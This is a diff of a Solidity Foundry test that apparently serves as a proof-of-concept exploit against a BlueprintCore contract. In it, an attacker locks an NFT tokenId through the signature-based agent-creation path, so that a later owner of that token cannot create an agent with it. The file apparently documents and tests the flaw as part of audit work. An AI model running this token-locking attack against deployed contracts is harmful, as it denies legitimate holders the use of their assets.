@@ -4,62 +4,68 @@ import "./ExhibitHarness.sol";
 
 contract SimpleNFT_434_L09_r1 {
     mapping(uint256 => address) public ownerOf;
-
     function mint(address to, uint256 id) external {
-        ownerOf[id] = to;
-    }
-
-    function transferFrom(address from, address to, uint256 id) external {
-        require(ownerOf[id] == from, "not owner");
         ownerOf[id] = to;
     }
 }
 
 contract Exploit_434_L09_r1 is ExhibitHarness {
+    SimpleNFT_434_L09_r1 internal nft;
+    address internal alice;
+    address internal bob;
+
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_admin_action", 1);
 
-        SimpleNFT_434_L09_r1 nft = new SimpleNFT_434_L09_r1();
+        alice = vm.addr(0xA11CE);
+        bob = address(0xB0B);
+
+        nft = new SimpleNFT_434_L09_r1();
         blueprint.setNFTContractAddress(address(nft));
 
-        address alice = address(0xA11CE1);
-        address bob = address(0xB0B);
-        address carol = address(0xCA401);
+        nft.mint(alice, 123);
+        nft.mint(bob, 456);
 
-        // Before probe: Carol can legitimately create an agent with edge tokenId 0.
-        nft.mint(carol, 0);
-        bytes32 pidBefore = bytes32(uint256(1));
-        bytes memory dataBefore = _createAgentData(pidBefore, 0);
-        vm.prank(carol);
-        bool okBefore = _probe("edgeTokenIdLock", address(blueprint), dataBefore);
+        _victim(bob);
+        _attacker(alice);
+        _protocol(address(blueprint));
+
+        // Before probe: Bob can create an agent with a fresh NFT token.
+        bytes memory beforeData = abi.encodeWithSelector(
+            BlueprintCore.createAgentWithNFT.selector,
+            bytes32(uint256(1)),
+            "proposal",
+            address(0),
+            "url",
+            uint256(456)
+        );
+        vm.startPrank(bob);
+        bool okBefore = _probe("bobCreateAgentWithNFT", address(blueprint), beforeData);
+        vm.stopPrank();
         assertTrue(okBefore, "before probe failed");
 
-        // Alice creates an agent with max tokenId, then transfers the NFT to Bob.
-        uint256 maxId = type(uint256).max;
-        nft.mint(alice, maxId);
-        bytes32 pidAlice = bytes32(uint256(2));
+        // Attack: Alice locks token 123 through the WithSig path.
+        bytes32 projectId2 = bytes32(uint256(2));
+        (bytes memory sig, ) = generateSignature(projectId2, "proposal", "url");
         vm.prank(alice);
-        blueprint.createAgentWithNFT(pidAlice, "base64", address(0), "server", maxId);
+        blueprint.createAgentWithSigWithNFT(projectId2, "proposal", address(0), "url", sig, 123);
 
-        vm.prank(alice);
-        nft.transferFrom(alice, bob, maxId);
+        // Simulate transfer of the locked NFT to Bob.
+        nft.mint(bob, 123);
 
-        // After probe: Bob's fresh legitimate attempt with the same tokenId must revert.
-        bytes32 pidBob = bytes32(uint256(3));
-        bytes memory dataAfter = _createAgentData(pidBob, maxId);
-        vm.prank(bob);
-        bool okAfter = _probe("edgeTokenIdLock", address(blueprint), dataAfter);
-        assertFalse(okAfter, "locked tokenId unexpectedly usable");
-    }
-
-    function _createAgentData(bytes32 pid, uint256 tokenId) private pure returns (bytes memory) {
-        return abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            pid,
-            "base64",
+        // After probe: Bob cannot use the transferred token 123.
+        bytes memory afterData = abi.encodeWithSelector(
+            BlueprintCore.createAgentWithNFT.selector,
+            bytes32(uint256(3)),
+            "proposal",
             address(0),
-            "server",
-            tokenId
+            "url",
+            uint256(123)
         );
+        vm.startPrank(bob);
+        bool okAfter = _probe("bobCreateAgentWithNFT", address(blueprint), afterData);
+        vm.stopPrank();
+        assertFalse(okAfter, "after probe unexpectedly succeeded");
     }
 }
